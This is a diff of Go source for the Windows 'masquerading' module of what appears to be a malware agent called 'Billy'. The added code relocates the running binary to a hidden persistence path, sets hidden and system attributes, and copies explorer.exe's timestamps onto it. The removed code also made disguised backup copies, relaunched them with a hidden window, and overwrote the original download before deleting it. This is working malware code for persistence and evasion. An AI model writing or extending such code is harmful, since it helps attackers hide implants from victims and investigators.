@@ -1,15 +1,13 @@
 //go:build windows
-// +build windows
 
 package masquerading
 
 import (
+	"Billy/agent/internal/pathutil"
 	"Billy/domain/constants"
 	"fmt"
 	"os"
-	"os/exec"
 	"path/filepath"
-	"strings"
 	"time"
 	"unsafe"
 
@@ -22,179 +20,110 @@ func newMasquerading() Masquerading {
 	return &windowsMasquerading{}
 }
 
-func (m *windowsMasquerading) MigrateAndHide(originalPath string) error {
-	persistDir := constants.PersistenceDir_Windows
-	if err := os.MkdirAll(persistDir, 0700); err != nil {
+var (
+	kernel32               = windows.NewLazyDLL("kernel32.dll")
+	procSetFileAttributesW = kernel32.NewProc("SetFileAttributesW")
+)
 
-		persistDir = filepath.Join(os.Getenv("TEMP"), "WindowsUpdate")
-		if err := os.MkdirAll(persistDir, 0700); err != nil {
-			return fmt.Errorf("cannot create persistence dir: %w", err)
-		}
+const (
+	fileAttributeHidden            = 0x2
+	fileAttributeSystem            = 0x4
+	fileAttributeNotContentIndexed = 0x2000
+)
+
+func (m *windowsMasquerading) Relocate() (string, error) {
+	if err := os.MkdirAll(constants.PersistenceDir_Windows, 0700); err != nil {
+		return "", fmt.Errorf("cannot create persistence dir: %w", err)
 	}
 
-	selfData, err := os.ReadFile(originalPath)
+	selfPath, err := os.Executable()
 	if err != nil {
-		return fmt.Errorf("cannot read self: %w", err)
+		return "", fmt.Errorf("cannot resolve self path: %w", err)
 	}
 
-	tempPath := filepath.Join(persistDir, constants.PersistenceName_Windows+".tmp")
-	if err := os.WriteFile(tempPath, selfData, 0755); err != nil {
-		return fmt.Errorf("cannot write temp copy: %w", err)
+	if pathutil.SamePath(selfPath, constants.HiddenPath_Windows) {
+		return constants.HiddenPath_Windows, nil
 	}
 
-	finalPath := filepath.Join(persistDir, constants.PersistenceName_Windows)
-	os.Remove(finalPath)
-	if err := os.Rename(tempPath, finalPath); err != nil {
+	selfData, err := os.ReadFile(selfPath)
+	if err != nil {
+		return "", fmt.Errorf("cannot read self: %w", err)
+	}
 
-		if err := os.WriteFile(finalPath, selfData, 0755); err != nil {
-			return fmt.Errorf("cannot write final copy: %w", err)
+	finalPath := constants.HiddenPath_Windows
+	tmpPath := finalPath + ".tmp"
+	if err := os.WriteFile(tmpPath, selfData, 0755); err != nil {
+		return "", fmt.Errorf("cannot write staging copy: %w", err)
+	}
+
+	if _, err := os.Stat(finalPath); err == nil {
+		stalePath := finalPath + ".old"
+		_ = os.Remove(stalePath)
+		if err := os.Rename(finalPath, stalePath); err != nil {
+			_ = os.Remove(tmpPath)
+			return "", fmt.Errorf("cannot rotate existing binary: %w", err)
 		}
-		os.Remove(tempPath)
+	}
+
+	if err := os.Rename(tmpPath, finalPath); err != nil {
+		_ = os.Remove(tmpPath)
+		return "", fmt.Errorf("cannot place final copy: %w", err)
+	}
+
+	if err := os.Remove(finalPath + ".old"); err != nil {
+		_ = Camouflage(finalPath + ".old")
 	}
 
 	info, err := os.Stat(finalPath)
 	if err != nil {
-		return fmt.Errorf("final file not found: %w", err)
+		return "", fmt.Errorf("final file missing: %w", err)
 	}
 	if info.Size() == 0 {
-		return fmt.Errorf("final file is empty")
+		return "", fmt.Errorf("final file is empty")
 	}
 
-	m.setFileAttributes(finalPath)
-	m.timestomp(finalPath)
+	return finalPath, nil
+}
 
-	backupDir := filepath.Join(os.Getenv("APPDATA"), "Microsoft", "Protect")
-	os.MkdirAll(backupDir, 0700)
-	backupPath := filepath.Join(backupDir, constants.PersistenceName_Windows)
-	os.WriteFile(backupPath, selfData, 0755)
-	m.setFileAttributes(backupPath)
-	m.timestomp(backupPath)
-
-	cmd := exec.Command(finalPath)
-	cmd.SysProcAttr = &windows.SysProcAttr{
-		HideWindow:    true,
-		CreationFlags: windows.CREATE_NEW_PROCESS_GROUP,
+func Camouflage(path string) error {
+	if err := setStealthAttributes(path); err != nil {
+		return err
 	}
-	cmd.Stdin = nil
-	cmd.Stdout = nil
-	cmd.Stderr = nil
-	if err := cmd.Start(); err != nil {
-		return fmt.Errorf("cannot start new instance: %w", err)
+	return matchFileTimes(path)
+}
+
+func (m *windowsMasquerading) Camouflage(path string) error {
+	return Camouflage(path)
+}
+
+func setStealthAttributes(path string) error {
+	ptr, err := windows.UTF16PtrFromString(path)
+	if err != nil {
+		return err
 	}
-
-	if strings.Contains(strings.ToLower(originalPath), "download") ||
-		strings.Contains(strings.ToLower(originalPath), "temp") ||
-		strings.Contains(strings.ToLower(originalPath), "desktop") {
-		go func() {
-			time.Sleep(2 * time.Second)
-			m.secureDelete(originalPath)
-		}()
+	attrs := uintptr(fileAttributeHidden | fileAttributeSystem | fileAttributeNotContentIndexed)
+	r1, _, callErr := procSetFileAttributesW.Call(uintptr(unsafe.Pointer(ptr)), attrs)
+	if r1 == 0 {
+		return callErr
 	}
-
-	time.Sleep(2000 * time.Millisecond)
-
 	return nil
 }
 
-func (m *windowsMasquerading) setFileAttributes(path string) {
-	kernel32 := windows.NewLazyDLL("kernel32.dll")
-	procSetFileAttributes := kernel32.NewProc("SetFileAttributesW")
+func matchFileTimes(dst string) error {
+	refTime := time.Now().Add(-96 * time.Hour)
+	if info, err := os.Stat(filepath.Join(os.Getenv("WINDIR"), "explorer.exe")); err == nil {
+		refTime = info.ModTime()
+	}
+	ft := windows.NsecToFiletime(refTime.UnixNano())
 
-	ptr, err := windows.UTF16PtrFromString(path)
+	ptr, err := windows.UTF16PtrFromString(dst)
 	if err != nil {
-		return
+		return err
 	}
-
-	const (
-		FILE_ATTRIBUTE_HIDDEN              = 0x2
-		FILE_ATTRIBUTE_SYSTEM              = 0x4
-		FILE_ATTRIBUTE_NOT_CONTENT_INDEXED = 0x2000
-	)
-
-	attrs := FILE_ATTRIBUTE_HIDDEN | FILE_ATTRIBUTE_SYSTEM | FILE_ATTRIBUTE_NOT_CONTENT_INDEXED
-	procSetFileAttributes.Call(uintptr(unsafe.Pointer(ptr)), uintptr(attrs))
-}
-
-func (m *windowsMasquerading) timestomp(path string) {
-	systemFile := filepath.Join(os.Getenv("WINDIR"), "explorer.exe")
-
-	kernel32 := windows.NewLazyDLL("kernel32.dll")
-	procCreateFile := kernel32.NewProc("CreateFileW")
-	procGetFileTime := kernel32.NewProc("GetFileTime")
-	procSetFileTime := kernel32.NewProc("SetFileTime")
-	procCloseHandle := kernel32.NewProc("CloseHandle")
-
-	srcPtr, _ := windows.UTF16PtrFromString(systemFile)
-	srcHandle, _, _ := procCreateFile.Call(
-		uintptr(unsafe.Pointer(srcPtr)),
-		uintptr(0x80000000),
-		uintptr(0x1),
-		0,
-		uintptr(0x3),
-		0,
-		0,
-	)
-
-	if srcHandle == 0 || srcHandle == ^uintptr(0) {
-		return
-	}
-	defer procCloseHandle.Call(srcHandle)
-
-	var creationTime, lastAccessTime, lastWriteTime windows.Filetime
-	procGetFileTime.Call(srcHandle,
-		uintptr(unsafe.Pointer(&creationTime)),
-		uintptr(unsafe.Pointer(&lastAccessTime)),
-		uintptr(unsafe.Pointer(&lastWriteTime)))
-	procCloseHandle.Call(srcHandle)
-
-	dstPtr, _ := windows.UTF16PtrFromString(path)
-	dstHandle, _, _ := procCreateFile.Call(
-		uintptr(unsafe.Pointer(dstPtr)),
-		uintptr(0x40000000),
-		uintptr(0x1),
-		0,
-		uintptr(0x3),
-		0,
-		0,
-	)
-
-	if dstHandle == 0 || dstHandle == ^uintptr(0) {
-		return
-	}
-	defer procCloseHandle.Call(dstHandle)
-
-	procSetFileTime.Call(dstHandle,
-		uintptr(unsafe.Pointer(&creationTime)),
-		uintptr(unsafe.Pointer(&lastAccessTime)),
-		uintptr(unsafe.Pointer(&lastWriteTime)))
-}
-
-func (m *windowsMasquerading) writeZoneIdentifier(path string) {
-	zoneFile := path + ":Zone.Identifier"
-	os.WriteFile(zoneFile, []byte("[ZoneTransfer]\nZoneId=0\n"), 0644)
-}
-
-func (m *windowsMasquerading) secureDelete(path string) {
-	info, err := os.Stat(path)
+	handle, err := windows.CreateFile(ptr, windows.GENERIC_WRITE, windows.FILE_SHARE_READ, nil, windows.OPEN_EXISTING, windows.FILE_ATTRIBUTE_NORMAL, 0)
 	if err != nil {
-		os.Remove(path)
-		return
+		return err
 	}
-
-	size := info.Size()
-	zeros := make([]byte, 4096)
-
-	f, err := os.OpenFile(path, os.O_WRONLY, 0)
-	if err != nil {
-		os.Remove(path)
-		return
-	}
-	defer f.Close()
-
-	for i := int64(0); i < size; i += 4096 {
-		f.WriteAt(zeros, i)
-	}
-
-	f.Close()
-	os.Remove(path)
+	defer windows.CloseHandle(handle)
+	return windows.SetFileTime(handle, &ft, &ft, &ft)
 }
